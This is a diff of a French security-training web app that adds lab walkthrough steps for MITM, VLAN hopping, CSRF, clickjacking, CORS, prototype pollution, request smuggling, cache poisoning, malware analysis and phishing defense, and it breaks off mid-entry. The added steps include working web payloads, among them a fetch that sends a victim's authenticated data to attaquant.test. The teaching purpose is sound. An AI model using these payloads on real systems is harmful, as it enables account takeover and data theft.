@@ -576,7 +576,7 @@ a.brand:hover{text-decoration:none}
    DONNÉES — le contenu est ici, l'affichage plus bas.
    fiche : les 13 champs du cahier des charges.
    ========================================================================= */
-const VERSION = "v2.3 — Codex : atelier guidé (étapes, copier, résultat attendu, cases « fait »), filtres de difficulté";
+const VERSION = "v2.4 — Codex : ateliers enrichis (toutes les fiches ont au moins 3 étapes guidées, labo only)";
 
 const CMD = (s)=>s; // lisibilité
 
@@ -959,7 +959,9 @@ const BOOK = {
           env:"Concept général — les démonstrations concrètes sont dans les fiches ARP, DNS et DHCP ci-dessous. Toutes sur réseau host-only isolé.",
           tools:["bettercap","ettercap","wireshark"],
           steps:[
-            {cmd:"sysctl -w net.ipv4.ip_forward=1", exp:"Active le routage sur Kali : la machine relaie le trafic qu'elle intercepte, pour rester invisible de la victime.", expect:"Renvoie net.ipv4.ip_forward = 1. Sans ça, la victime perd Internet dès le début de l'attaque — symptôme révélateur."}
+            {cmd:"sysctl -w net.ipv4.ip_forward=1", exp:"Active le routage sur Kali : la machine relaie le trafic qu'elle intercepte, pour rester invisible de la victime.", expect:"Renvoie net.ipv4.ip_forward = 1. Sans ça, la victime perd Internet dès le début de l'attaque — symptôme révélateur."},
+            {cmd:"bettercap -iface eth0  →  net.probe on", exp:"Sur le réseau host-only, bettercap découvre les hôtes présents avant de choisir une technique de détournement.", expect:"La liste des hôtes (IP + MAC) du segment s'affiche : tu sais qui parle à qui, donc qui intercepter."},
+            {cmd:"wireshark &  (filtre : http)", exp:"Une fois placé au milieu via une fiche enfant (ARP, DNS ou DHCP ci-dessous), on confirme la position.", expect:"Le trafic HTTP en clair des deux victimes défile chez toi → position MITM confirmée. Le HTTPS reste illisible (HSTS tient) : c'est la limite du MITM."}
           ],
           errors:["La victime perd sa connexion : ip_forward n'est pas activé, ou le relais est saturé. En labo c'est un bon signal d'apprentissage ; en vrai, c'est ce qui fait détecter l'attaque."]
         },
@@ -1181,7 +1183,9 @@ const BOOK = {
           env:"Essentiellement conceptuel sur un PC seul. Pour pratiquer : émulateur réseau (GNS3/EVE-NG) ou un vrai switch managé de labo.",
           tools:["yersinia","émulateur réseau (GNS3)"],
           steps:[
-            {cmd:"# switch spoofing : yersinia forge des paquets DTP pour négocier un trunk", exp:"On illustre la négociation DTP abusive ; le port devient trunk et laisse passer tous les VLAN.", expect:"Sur un switch vulnérable (DTP auto), le port bascule en trunk. Sur un switch durci (DTP désactivé), rien ne se passe — ce qui est l'objectif défensif."}
+            {cmd:"# switch spoofing : yersinia forge des paquets DTP pour négocier un trunk", exp:"On illustre la négociation DTP abusive ; le port devient trunk et laisse passer tous les VLAN.", expect:"Sur un switch vulnérable (DTP auto), le port bascule en trunk. Sur un switch durci (DTP désactivé), rien ne se passe — ce qui est l'objectif défensif."},
+            {cmd:"scapy: sendp(Ether()/Dot1Q(vlan=1)/Dot1Q(vlan=20)/IP(dst=\"10.0.20.5\")/ICMP())", exp:"Double tagging : une trame à DEUX étiquettes 802.1Q (VLAN natif 1 + VLAN cible 20), à tester sur un émulateur GNS3.", expect:"Si le VLAN natif n'est pas forcé-tagué, le 1er switch retire l'étiquette 1 et le 2e livre la trame dans le VLAN 20 (injection unidirectionnelle). Switch durci (vlan dot1q tag native) → trame rejetée."},
+            {cmd:"show interfaces Fa0/1 switchport | include Negotiation", exp:"Côté défense, on vérifie la configuration du port d'accès sur le switch (ou l'émulateur).", expect:"Un port durci affiche « Negotiation of Trunking: Off » et le mode access → ni switch spoofing ni trunk négocié possible. C'est la parade concrète."}
           ],
           errors:["Rien ne fonctionne sur du matériel récent : beaucoup de switches ont DTP désactivé par défaut et rejettent le double tagging. C'est la preuve que la configuration compte plus que le modèle."]
         },
@@ -1359,7 +1363,9 @@ const BOOK = {
           env:"Essentiellement conceptuel/mesure. On NE lance PAS d'attaque par réflexion (elle viserait des tiers). On mesure le facteur d'amplification sur son propre serveur de labo.",
           tools:["dig (mesure)","un serveur DNS/NTP de labo"],
           steps:[
-            {cmd:"dig ANY exemple-labo.local @10.10.10.5 | grep ';; MSG SIZE'", exp:"Sur un résolveur de TON labo, on compare la taille de la requête à celle de la réponse pour quantifier l'amplification — sans usurper quoi que ce soit.", expect:"La taille de réponse rapportée à celle de la requête donne le facteur d'amplification. C'est la mesure qui explique le danger, sans réaliser l'attaque."}
+            {cmd:"dig ANY exemple-labo.local @10.10.10.5 | grep ';; MSG SIZE'", exp:"Sur un résolveur de TON labo, on compare la taille de la requête à celle de la réponse pour quantifier l'amplification — sans usurper quoi que ce soit.", expect:"La taille de réponse rapportée à celle de la requête donne le facteur d'amplification. C'est la mesure qui explique le danger, sans réaliser l'attaque."},
+            {cmd:"tcpdump -ni eth0 udp port 53 -c 2", exp:"On capture la requête et la réponse DNS pour lire les octets exacts de chaque côté.", expect:"Tu lis la taille précise requête vs réponse (ex. ~60 o → ~3000 o ≈ ×50). C'est ce rapport qu'un attaquant exploiterait — en labo on ne fait que le mesurer."},
+            {cmd:"dig +short google.com A @10.10.10.5", exp:"Test défensif : ton résolveur de labo répond-il en récursif à un client non autorisé (= réflecteur ouvert) ?", expect:"Un résolveur durci renvoie REFUSED pour un client hors périmètre. S'il répond, il est « ouvert » et peut servir d'amplificateur à un tiers → à fermer immédiatement."}
           ],
           errors:["Tentation de viser un réflecteur public : c'est une attaque réelle contre des tiers, interdite. On reste sur la mesure en labo.","Pas de facteur notable : le service de labo est déjà durci (réponses limitées) — exactement ce qu'on veut en production."]
         },
@@ -1537,7 +1543,9 @@ const BOOK = {
           env:"Labo radio avec TON SSID de test. Ne jamais diffuser le SSID d'un tiers.",
           tools:["hostapd / airgeddon / wifiphisher"],
           steps:[
-            {cmd:"# airgeddon : menu Evil Twin → même SSID que ton AP de test + portail captif", exp:"airgeddon orchestre deauth + AP jumeau + portail captif en guidé, pour comprendre l'enchaînement complet.", expect:"Ton client de test, poussé hors du vrai AP, rejoint le jumeau et tombe sur le faux portail. Démonstration du mécanisme de A à Z."}
+            {cmd:"# airgeddon : menu Evil Twin → même SSID que ton AP de test + portail captif", exp:"airgeddon orchestre deauth + AP jumeau + portail captif en guidé, pour comprendre l'enchaînement complet.", expect:"Ton client de test, poussé hors du vrai AP, rejoint le jumeau et tombe sur le faux portail. Démonstration du mécanisme de A à Z."},
+            {cmd:"sudo airodump-ng wlan0mon", exp:"Reconnaissance sur TON réseau de test : repérer le SSID, son BSSID et ses clients avant de monter le jumeau.", expect:"Un tableau des AP et des clients : tu notes le BSSID et le canal de ton AP de test — c'est ce que le jumeau va copier."},
+            {cmd:"sudo airodump-ng wlan0mon   # jumeau actif", exp:"Côté détection, on observe la signature laissée par le jumeau une fois allumé.", expect:"Le même SSID apparaît avec DEUX BSSID (MAC) différents → exactement l'IOC qu'un WIDS détecte. Avec WPA3 + 802.11w, les deauth échouent et les clients ne migrent pas."}
           ],
           errors:["Les clients ne migrent pas : signal du jumeau trop faible, ou PMF/WPA3 qui bloque les deauth.","HTTPS qui alerte : le portail ne peut pas usurper un vrai certificat — la protection TLS tient."]
         },
@@ -1901,7 +1909,9 @@ const BOOK = {
           env:"DVWA CSRF (changement de mot de passe), ou lab PortSwigger.",
           tools:["navigateur","Burp Suite (générateur de PoC CSRF)"],
           steps:[
-            {cmd:"<form action=\"http://10.10.10.10/change\" method=POST><input name=pass value=hacked></form><script>document.forms[0].submit()<\\/script>", exp:"Une page tierce soumet automatiquement un formulaire vers l'action de changement de mot de passe.", expect:"Si la victime est connectée et qu'aucun jeton n'est requis, son mot de passe change. Avec un jeton anti-CSRF ou SameSite=Strict, la requête est rejetée."}
+            {cmd:"# Burp Proxy : capture le POST de changement de mot de passe, cherche un champ de jeton (user_token)", exp:"Avant de forger, on vérifie si l'action sensible exige une preuve imprévisible ou se contente du cookie.", expect:"En DVWA niveau low, la requête ne porte qu'un cookie de session, aucun jeton : elle est donc forgeable depuis une page tierce."},
+            {cmd:"<form action=\"http://10.10.10.10/change\" method=POST><input name=pass value=hacked></form><script>document.forms[0].submit()<\\/script>", exp:"Une page tierce soumet automatiquement un formulaire vers l'action de changement de mot de passe.", expect:"Si la victime est connectée et qu'aucun jeton n'est requis, son mot de passe change tout seul à l'ouverture de la page."},
+            {cmd:"<img src=\"http://10.10.10.10/change?pass=hacked\">", exp:"Variante GET : si l'action accepte GET, une simple balise image (page ou e-mail) suffit.", expect:"Le mot de passe change au seul chargement de l'image. Repose ensuite le cookie en SameSite=Strict et rejoue : le navigateur ne joint plus le cookie en contexte tiers, l'action échoue — c'est la parade."}
           ],
           errors:["Rejet immédiat : un jeton anti-CSRF est présent (bonne pratique) ou le cookie est SameSite.","L'action est en GET : encore plus facile à forger (un simple <img>) — et une raison de plus de ne pas utiliser GET pour des actions."]
         },
@@ -2050,7 +2060,9 @@ const BOOK = {
           env:"Page de labo locale encadrant ton appli de test.",
           tools:["navigateur","HTML statique"],
           steps:[
-            {cmd:"<iframe src=\"http://10.10.10.10/action\" style=\"opacity:0;position:absolute\"></iframe>", exp:"Charge le site cible en transparent par-dessus un leurre positionné sous le bouton d'action.", expect:"Si le site accepte d'être encadré, le clic sur le leurre actionne le vrai bouton. Avec X-Frame-Options: DENY, l'iframe refuse de charger — attaque impossible."}
+            {cmd:"curl -sI http://10.10.10.10/action | grep -iE 'x-frame-options|content-security-policy'", exp:"On vérifie d'abord si la cible s'autorise à être chargée dans une iframe.", expect:"Aucune ligne X-Frame-Options ni frame-ancestors → le site est encadrable. Si DENY/SAMEORIGIN apparaît, l'attaque est bloquée d'emblée."},
+            {cmd:"<iframe src=\"http://10.10.10.10/action\" style=\"opacity:0.2;position:absolute;top:-120px\"></iframe>", exp:"En labo on garde une opacité visible pour ALIGNER le leurre sur le vrai bouton (on repasse à 0 ensuite).", expect:"Tu vois le vrai bouton se superposer à ton leurre « Cliquez ici » : ajuste top/left jusqu'à ce qu'ils coïncident."},
+            {cmd:"<iframe src=\"http://10.10.10.10/action\" style=\"opacity:0;position:absolute\"></iframe>", exp:"Opacité 0 : l'iframe devient invisible au-dessus du leurre.", expect:"Le clic de la victime sur le leurre traverse vers le vrai bouton du site cible. Avec X-Frame-Options: DENY, l'iframe refuse de charger — attaque impossible."}
           ],
           errors:["L'iframe reste blanche/refuse : X-Frame-Options ou frame-ancestors protègent le site (bonne pratique).","Cookies SameSite : peuvent empêcher l'action de s'exécuter dans le contexte iframe tiers."]
         },
@@ -2083,7 +2095,9 @@ const BOOK = {
           env:"API de labo renvoyant des en-têtes CORS.",
           tools:["Burp Suite","navigateur"],
           steps:[
-            {cmd:"requête avec en-tête  Origin: https://attaquant.test", exp:"On observe la réponse : l'API reflète-t-elle cette origine dans Access-Control-Allow-Origin avec Allow-Credentials: true ?", expect:"Si oui, la configuration est vulnérable : un site tiers peut lire les réponses authentifiées. Si l'API renvoie une liste blanche fixe, c'est sûr."}
+            {cmd:"curl -sI -H 'Origin: https://attaquant.test' http://10.10.10.10/api/me | grep -i access-control", exp:"On envoie une origine arbitraire et on lit les en-têtes CORS renvoyés par l'API.", expect:"Vulnérable si la réponse contient Access-Control-Allow-Origin: https://attaquant.test ET Access-Control-Allow-Credentials: true. Une liste blanche fixe = sûr."},
+            {cmd:"fetch('http://10.10.10.10/api/me',{credentials:'include'}).then(r=>r.text()).then(d=>fetch('http://attaquant.test/log?d='+btoa(d)))", exp:"Depuis une page attaquante, requête AUTHENTIFIÉE vers la cible puis exfiltration de la réponse.", expect:"Si CORS est permissif, la réponse (données de la victime connectée) est lisible et part vers l'attaquant. Sinon le navigateur bloque la lecture (erreur CORS en console)."},
+            {cmd:"# Rejoue après avoir figé une liste blanche d'origines côté serveur", exp:"On vérifie que le correctif marche : l'API ne doit refléter QUE les origines de confiance.", expect:"Access-Control-Allow-Origin ne renvoie plus attaquant.test ; le fetch tiers n'obtient plus la réponse."}
           ],
           errors:["Origine non reflétée / liste blanche : configuration correcte.","Allow-Credentials absent : la lecture authentifiée inter-origine est bloquée par le navigateur."]
         },
@@ -2116,7 +2130,9 @@ const BOOK = {
           env:"Lab PortSwigger prototype pollution (côté client ou serveur).",
           tools:["Burp Suite","console navigateur"],
           steps:[
-            {cmd:"JSON: {\"__proto__\":{\"polluted\":\"oui\"}}", exp:"Envoie une clé __proto__ dans un JSON que l'appli fusionne ; on tente de polluer Object.prototype.", expect:"Après la requête, un objet quelconque possède ({}).polluted === 'oui' : la pollution a réussi. L'étape suivante cherche un gadget pour l'exploiter."}
+            {cmd:"JSON: {\"__proto__\":{\"polluted\":\"oui\"}}", exp:"Envoie une clé __proto__ dans un JSON que l'appli fusionne ; on tente de polluer Object.prototype.", expect:"La requête est acceptée. Aucun effet visible encore : il faut vérifier la pollution à l'étape suivante."},
+            {cmd:"console: ({}).polluted", exp:"Dans la console du navigateur (ou côté Node), on crée un objet neuf et on lit la propriété.", expect:"({}).polluted === 'oui' → Object.prototype est pollué : TOUTES les instances d'objet héritent de la propriété injectée."},
+            {cmd:"?__proto__[transport_url]=//attaquant.test/x.js", exp:"Sur le lab PortSwigger, on pollue une propriété qu'un script de la page lit ensuite pour charger une ressource (le « gadget »).", expect:"Le script charge l'URL polluée → exécution de code côté client (XSS). C'est le gadget qui change la pollution en impact réel ; sans gadget, la faille reste à potentiel."}
           ],
           errors:["Clé ignorée : l'appli filtre __proto__/constructor (bonne pratique) ou utilise Map plutôt que des objets.","Pollution sans impact : aucun gadget exploitable présent — la faille existe mais reste à fort potentiel plutôt qu'à impact immédiat."]
         },
@@ -2182,7 +2198,9 @@ const BOOK = {
           env:"Labs PortSwigger « HTTP request smuggling » (navigateur). Reproduire ailleurs est à proscrire.",
           tools:["Burp Suite","HTTP Request Smuggler (extension)"],
           steps:[
-            {cmd:"# Burp : envoyer une requête avec Content-Length ET Transfer-Encoding: chunked contradictoires", exp:"On observe si la chaîne se désynchronise (réponse décalée, délai) pour identifier CL.TE ou TE.CL.", expect:"Un comportement révélateur (timeout maîtrisé, réponse à la requête du voisin) confirme la désync. Les labs PortSwigger guident pas à pas."}
+            {cmd:"# Burp : envoyer une requête avec Content-Length ET Transfer-Encoding: chunked contradictoires", exp:"On observe si la chaîne se désynchronise (réponse décalée, délai) pour identifier CL.TE ou TE.CL.", expect:"Un comportement révélateur (timeout maîtrisé, réponse à la requête du voisin) confirme la désync. Les labs PortSwigger guident pas à pas."},
+            {cmd:"# CL.TE : en-têtes  Content-Length: 6  +  Transfer-Encoding: chunked   | corps :  0\\r\\n\\r\\nG", exp:"Charge utile de détection classique : le front suit Content-Length, le back suit chunked et voit le G isolé.", expect:"Le back-end interprète le G restant comme le début de la requête suivante → le visiteur d'après reçoit une erreur type « Unrecognized method GPOST » : la désync CL.TE est prouvée (lab PortSwigger)."},
+            {cmd:"# rejoue la même requête CL+TE contre une cible normalisée (HTTP/2 bout-en-bout)", exp:"Côté défense, on vérifie qu'une infra saine refuse l'ambiguïté.", expect:"La requête portant à la fois CL et TE est rejetée (400) ou normalisée : plus de désync. La parade = rejeter toute requête CL+TE et rester en HTTP/2 de bout en bout."}
           ],
           errors:["Pas de désync : l'infrastructure normalise HTTP (HTTP/2 de bout en bout, rejet des requêtes ambiguës) — bonne protection.","Très sensible au timing : s'appuyer sur l'extension et refaire plusieurs fois."]
         },
@@ -2219,7 +2237,9 @@ const BOOK = {
           env:"Labs PortSwigger dédiés (navigateur).",
           tools:["Burp Suite","Param Miner (extension)"],
           steps:[
-            {cmd:"# injecter un en-tête non pris dans la clé (ex. X-Forwarded-Host) reflété dans la page", exp:"Si l'en-tête est reflété (ex. dans une URL de script) mais ignoré par la clé de cache, on empoisonne la réponse mise en cache.", expect:"Les visiteurs suivants reçoivent la version empoisonnée (ex. un script pointant vers l'attaquant). Param Miner aide à trouver ces en-têtes non-clés."}
+            {cmd:"# injecter un en-tête non pris dans la clé (ex. X-Forwarded-Host) reflété dans la page", exp:"Si l'en-tête est reflété (ex. dans une URL de script) mais ignoré par la clé de cache, on empoisonne la réponse mise en cache.", expect:"Les visiteurs suivants reçoivent la version empoisonnée (ex. un script pointant vers l'attaquant). Param Miner aide à trouver ces en-têtes non-clés."},
+            {cmd:"curl -s http://cible/ -H 'X-Forwarded-Host: attaquant.test' ; curl -s http://cible/", exp:"On injecte l'en-tête une fois, puis on redemande la page SANS lui pour voir si le poison a été mis en cache.", expect:"Si la 2e réponse (sans en-tête) contient encore attaquant.test, l'entrée est empoisonnée pour tous. Vérifie l'en-tête X-Cache: hit pour confirmer que ça vient du cache."},
+            {cmd:"GET /compte/profil.css", exp:"Web cache deception : une URL privée déguisée en fichier statique (suffixe .css) pour que le cache la stocke.", expect:"Si le cache stocke la page privée parce que l'URL « finit en .css », l'attaquant redemande /compte/profil.css et récupère les données de la victime. Parade : cacheabilité selon le type réel, jamais l'extension."}
           ],
           errors:["Rien n'est reflété / clé de cache complète : configuration saine.","Réponse non cacheable : les en-têtes Cache-Control l'empêchent (bonne pratique pour les pages dynamiques)."]
         },
@@ -2482,7 +2502,9 @@ const BOOK = {
           env:"Conceptuel + renvois. Le vol de session se pratique au Ch. 2 ; le phishing au Ch. 13, sur infrastructure de labo fermée.",
           tools:["(voir chapitres liés)"],
           steps:[
-            {cmd:"# étude : comparer SMS vs TOTP vs FIDO2 face au phishing en temps réel", exp:"On raisonne sur ce qu'un proxy AiTM peut relayer : un code TOTP/SMS oui, une assertion FIDO2 non (liée à l'origine).", expect:"Conclusion : seules les clés FIDO2/passkeys résistent au phishing AiTM, car la signature est liée au domaine légitime et ne peut être rejouée ailleurs."}
+            {cmd:"# étude : comparer SMS vs TOTP vs FIDO2 face au phishing en temps réel", exp:"On raisonne sur ce qu'un proxy AiTM peut relayer : un code TOTP/SMS oui, une assertion FIDO2 non (liée à l'origine).", expect:"Conclusion : seules les clés FIDO2/passkeys résistent au phishing AiTM, car la signature est liée au domaine légitime et ne peut être rejouée ailleurs."},
+            {cmd:"oathtool --totp -b \"TON_SECRET_BASE32_DE_TEST\"", exp:"En labo, on génère un code TOTP de son propre compte de test pour voir ce que c'est vraiment.", expect:"Un simple nombre à 6 chiffres valable 30 s. Un proxy AiTM peut le capter et le rejouer dans la fenêtre → le TOTP ne résiste pas au phishing en temps réel."},
+            {cmd:"# enregistrer une passkey FIDO2 sur un compte de test (démo : webauthn.io)", exp:"On enrôle une clé FIDO2/passkey sur son propre compte pour comprendre pourquoi elle tient.", expect:"La clé signe un défi LIÉ à l'origine (le domaine). Sur un faux domaine, la signature est invalide → le proxy AiTM ne peut rien rejouer. C'est la seule MFA anti-phishing."}
           ],
           errors:["Croire que 'MFA = invulnérable' : faux pour SMS/push. La bonne question est 'quel type de MFA'.","Tenter un push bombing sur un vrai compte : c'est une attaque réelle — on reste sur l'étude et le labo."]
         },
@@ -2979,7 +3001,9 @@ const BOOK = {
           env:"Essentiellement conceptuel ici + binaires de labo dédiés (wargames heap).",
           tools:["gdb/pwndbg","pwntools"],
           steps:[
-            {cmd:"# pwndbg : observer le tas (bins, chunks) avant/après un free puis une réallocation", exp:"On visualise comment un bloc libéré peut être réattribué, base du use-after-free.", expect:"La commande d'inspection du tas montre le bloc passer en liste libre puis être réutilisé : on comprend comment un pointeur pendant devient exploitable."}
+            {cmd:"# pwndbg : observer le tas (bins, chunks) avant/après un free puis une réallocation", exp:"On visualise comment un bloc libéré peut être réattribué, base du use-after-free.", expect:"La commande d'inspection du tas montre le bloc passer en liste libre puis être réutilisé : on comprend comment un pointeur pendant devient exploitable."},
+            {cmd:"gcc -fsanitize=address -g uaf.c -o uaf && ./uaf", exp:"On compile un petit programme de labo avec AddressSanitizer, qui instrumente la mémoire.", expect:"ASan imprime « heap-use-after-free » avec les piles d'allocation, de libération et d'usage → la faille est localisée au fichier:ligne, sans deviner."},
+            {cmd:"pwndbg> heap   puis   pwndbg> bins", exp:"Sous gdb/pwndbg, on inspecte l'état de l'allocateur glibc (chunks et listes libres).", expect:"Après un free, le chunk entre dans la tcache ; une réallocation de même taille te le rend → tu vois concrètement la réoccupation qui rend un pointeur pendant exploitable."}
           ],
           errors:["Allocateur durci (glibc récente : vérifications de métadonnées) : beaucoup de techniques classiques échouent — bonne évolution défensive.","Comportement non déterministe : le tas dépend de l'historique d'allocation ; d'où le 'heap feng shui'."]
         },
@@ -3194,7 +3218,9 @@ const BOOK = {
           env:"Analyse défensive en labo isolé.",
           tools:["procmon","analyse réseau","PEStudio"],
           steps:[
-            {cmd:"# observer les accès aux magasins de secrets du navigateur en bac à sable", exp:"On regarde si l'échantillon lit les bases de mots de passe/cookies des navigateurs.", expect:"Des accès aux fichiers de profils de navigateur (Login Data, cookies) suivis d'une connexion sortante : le motif infostealer."}
+            {cmd:"# observer les accès aux magasins de secrets du navigateur en bac à sable", exp:"On regarde si l'échantillon lit les bases de mots de passe/cookies des navigateurs.", expect:"Des accès aux fichiers de profils de navigateur (Login Data, cookies) suivis d'une connexion sortante : le motif infostealer."},
+            {cmd:"strings -n 8 echantillon.bin | grep -iE 'Login Data|cookies|wallet|Local State'", exp:"Analyse statique en VM isolée : on cherche, SANS exécuter, les chemins ciblés par l'échantillon.", expect:"Des chaînes pointant vers Login Data, cookies, Local State, wallets → la liste des cibles de l'infostealer apparaît avant toute exécution."},
+            {cmd:"Procmon : filtre  Path contains \\\\User Data\\\\  +  Operation is ReadFile", exp:"Analyse dynamique en bac à sable : on suit en direct les lectures de fichiers du navigateur.", expect:"L'échantillon lit en rafale Login Data/cookies puis ouvre une connexion sortante → motif infostealer confirmé, sur machine jetable uniquement."}
           ],
           errors:["Croire qu'un infostealer est 'juste' un vol de mots de passe : le vol de cookies de session est souvent pire (contourne la MFA).","Analyser hors labo : exfiltration réelle possible."]
         },
@@ -3227,7 +3253,9 @@ const BOOK = {
           env:"Analyse défensive : étude du trafic C2 en labo isolé (sans joindre le vrai C2).",
           tools:["Wireshark","analyse de beacon","sandbox réseau simulé (inetsim)"],
           steps:[
-            {cmd:"# en labo : observer la régularité du beacon et les motifs de trafic", exp:"On caractérise le C2 : intervalle régulier, taille constante, domaine inhabituel — sans contacter le vrai serveur.", expect:"Un trafic périodique et régulier (le 'battement') vers un domaine suspect : la signature comportementale d'un C2."}
+            {cmd:"# en labo : observer la régularité du beacon et les motifs de trafic", exp:"On caractérise le C2 : intervalle régulier, taille constante, domaine inhabituel — sans contacter le vrai serveur.", expect:"Un trafic périodique et régulier (le 'battement') vers un domaine suspect : la signature comportementale d'un C2."},
+            {cmd:"inetsim   # faux Internet, puis exécuter l'échantillon pointé vers ce réseau", exp:"inetsim simule Internet : le malware « rappelle à la maison » chez le simulateur, jamais chez le vrai C2.", expect:"Tu captures l'intervalle de beacon et le format des requêtes en toute sécurité : le vrai serveur n'est jamais contacté."},
+            {cmd:"rita show-beacons resultats-zeek   # (ou analyse du conn.log de Zeek)", exp:"On quantifie la régularité des connexions pour distinguer un beacon d'un trafic légitime.", expect:"RITA/Zeek attribuent un score de beaconing élevé à la destination (intervalle quasi constant, taille stable) → signature comportementale du C2, même chiffré."}
           ],
           errors:["Contacter le vrai C2 depuis le labo : révèle l'analyse et peut déclencher des ordres — utiliser un simulateur réseau (inetsim).","Confondre trafic légitime périodique (mises à jour) et beacon : analyser la destination et le contenu."]
         },
@@ -3267,7 +3295,9 @@ const BOOK = {
           env:"Analyse défensive : détection comportementale et mémoire, en labo.",
           tools:["journalisation PowerShell (script block logging)","Sysmon","Volatility"],
           steps:[
-            {cmd:"# activer/lire la journalisation des blocs de script PowerShell et Sysmon", exp:"On capture le COMPORTEMENT (commandes, injections, LOLBins) plutôt que des fichiers.", expect:"Des traces de commandes encodées, d'injection de processus ou d'usage détourné de certutil/rundll32 : les indicateurs qui restent même sans fichier."}
+            {cmd:"# activer/lire la journalisation des blocs de script PowerShell et Sysmon", exp:"On capture le COMPORTEMENT (commandes, injections, LOLBins) plutôt que des fichiers.", expect:"Des traces de commandes encodées, d'injection de processus ou d'usage détourné de certutil/rundll32 : les indicateurs qui restent même sans fichier."},
+            {cmd:"Get-WinEvent Microsoft-Windows-PowerShell/Operational | ? { $_.Id -eq 4104 }", exp:"On lit les blocs de script PowerShell journalisés (script block logging) dans le journal Windows.", expect:"Les scripts exécutés apparaissent en clair, même ceux passés en -EncodedCommand base64 → le comportement est visible alors qu'aucun fichier n'a été écrit sur disque."},
+            {cmd:"vol.py -f memoire.raw windows.malfind", exp:"Analyse mémoire (Volatility) d'un dump de la VM : on cherche du code injecté sans fichier associé.", expect:"malfind repère des régions mémoire exécutables injectées dans des processus légitimes (RWX, en-tête PE sans fichier sur disque) → l'injection fileless devient visible."}
           ],
           errors:["Chercher un fichier à scanner : il n'y en a pas. Il faut la télémétrie comportementale (Sysmon/EDR).","Bac à sable détecté par le malware (anti-analyse) : prévoir des environnements réalistes."]
         },
@@ -3375,7 +3405,9 @@ const BOOK = {
           env:"Étude de cas + exercice de procédure interne (jeu de rôle), pas d'attaque réelle.",
           tools:["(procédures, pas d'outils offensifs)"],
           steps:[
-            {cmd:"# exercice : simuler une demande de virement urgent et tester la procédure de vérification", exp:"On vérifie que l'équipe applique le contrôle hors canal (rappel sur un numéro connu) avant tout paiement.", expect:"La procédure doit bloquer la demande : confirmation par un second canal et un second valideur. C'est la parade, non technique."}
+            {cmd:"# exercice : simuler une demande de virement urgent et tester la procédure de vérification", exp:"On vérifie que l'équipe applique le contrôle hors canal (rappel sur un numéro connu) avant tout paiement.", expect:"La procédure doit bloquer la demande : confirmation par un second canal et un second valideur. C'est la parade, non technique."},
+            {cmd:"# inspecter les en-têtes : From affiché vs Return-Path/Reply-To, et résultats SPF/DKIM/DMARC", exp:"On lit la source d'un e-mail suspect pour distinguer usurpation et compromission réelle.", expect:"Un From « PDG » mais un Return-Path/Reply-To sur un domaine ressemblant, avec DMARC=fail → usurpation. Les en-têtes ne mentent pas, le nom affiché si."},
+            {cmd:"dig +short TXT _dmarc.ton-domaine.fr", exp:"Côté défense, on vérifie la politique DMARC qui protège SON propre domaine.", expect:"Une politique p=reject empêche qu'on écrive en ton nom. p=none ou enregistrement absent = usurpation triviale de ton domaine → à corriger en priorité."}
           ],
           errors:["Croire que c'est 'juste' un problème technique : le BEC contourne la technique par l'humain.","Absence de procédure de double validation : la faille n°1."]
         },
@@ -3413,7 +3445,9 @@ const BOOK = {
           env:"Sensibilisation et étude ; aucun appel/SMS vers des tiers non consentants.",
           tools:["(sensibilisation)"],
           steps:[
-            {cmd:"# analyser un QR code suspect : décoder l'URL AVANT de l'ouvrir", exp:"On extrait l'URL encodée dans le QR (lecteur qui affiche sans ouvrir) pour l'inspecter.", expect:"L'URL réelle apparaît : domaine ressemblant, raccourcisseur, ou page de connexion usurpée. Vérifier avant d'agir est la parade."}
+            {cmd:"# analyser un QR code suspect : décoder l'URL AVANT de l'ouvrir", exp:"On extrait l'URL encodée dans le QR (lecteur qui affiche sans ouvrir) pour l'inspecter.", expect:"L'URL réelle apparaît : domaine ressemblant, raccourcisseur, ou page de connexion usurpée. Vérifier avant d'agir est la parade."},
+            {cmd:"zbarimg qrcode.png", exp:"Décodage hors ligne d'un QR code suspect : on lit l'URL dans le terminal, sans navigateur.", expect:"L'URL brute s'affiche : domaine ressemblant ou raccourcisseur visible AVANT tout clic. Le quishing ne survit pas à cette vérification."},
+            {cmd:"curl -sI https://bit.ly/xxxx | grep -i location", exp:"On déplie un lien raccourci sans charger la page piégée (on lit juste la redirection).", expect:"L'en-tête Location révèle la vraie destination derrière le raccourcisseur, sans jamais exécuter la page de phishing."}
           ],
           errors:["Rappeler le numéro fourni par l'appelant : toujours rappeler le numéro officiel connu, pas celui donné.","Scanner un QR code sans vérifier la destination."]
         },
@@ -3453,7 +3487,9 @@ const BOOK = {
           env:"Sensibilisation / test physique UNIQUEMENT sous mandat (red team physique autorisée).",
           tools:["(scénarios, sensibilisation)"],
           steps:[
-            {cmd:"# exercice de sensibilisation : jeu de rôle 'faux technicien' et test du réflexe de vérification", exp:"On teste si les employés vérifient une identité/un badge avant de donner un accès.", expect:"Le bon réflexe : vérifier l'identité auprès d'un canal officiel, ne pas tenir la porte à un inconnu, signaler. C'est culturel, pas technique."}
+            {cmd:"# exercice de sensibilisation : jeu de rôle 'faux technicien' et test du réflexe de vérification", exp:"On teste si les employés vérifient une identité/un badge avant de donner un accès.", expect:"Le bon réflexe : vérifier l'identité auprès d'un canal officiel, ne pas tenir la porte à un inconnu, signaler. C'est culturel, pas technique."},
+            {cmd:"# clé USB « trouvée » : ne JAMAIS la brancher sur un poste ; l'examiner en VM jetable, autorun désactivé", exp:"Réaction défensive au baiting : neutraliser la curiosité par une procédure.", expect:"En VM isolée sans auto-exécution, tu peux inspecter le contenu (fichiers LNK/scripts piégés, → BadUSB) sans risque pour le parc. En production : remettre la clé à la sécurité, pas la brancher."},
+            {cmd:"# audit (sous mandat) : tester le sas anti-tailgating et le réflexe « challenge » à l'accueil", exp:"On évalue les contrôles d'accès physiques, uniquement avec un mandat écrit et un périmètre défini.", expect:"Un accueil formé exige badge/escorte et un sas ne laisse pas passer deux personnes sur un badge → l'accès physique tient. Sans mandat écrit, aucun test en réel (intrusion)."}
           ],
           errors:["Mener un test d'intrusion physique sans mandat écrit : illégal (intrusion).","Culpabiliser les employés : l'objectif est une culture de vérification bienveillante, pas la peur."]
         },
@@ -3728,7 +3764,9 @@ const BOOK = {
           env:"Matériel et badges personnels uniquement ; on compare un badge ancien non chiffré et un badge moderne.",
           tools:["lecteur/émulateur RFID (ex. outil multi-protocoles)"],
           steps:[
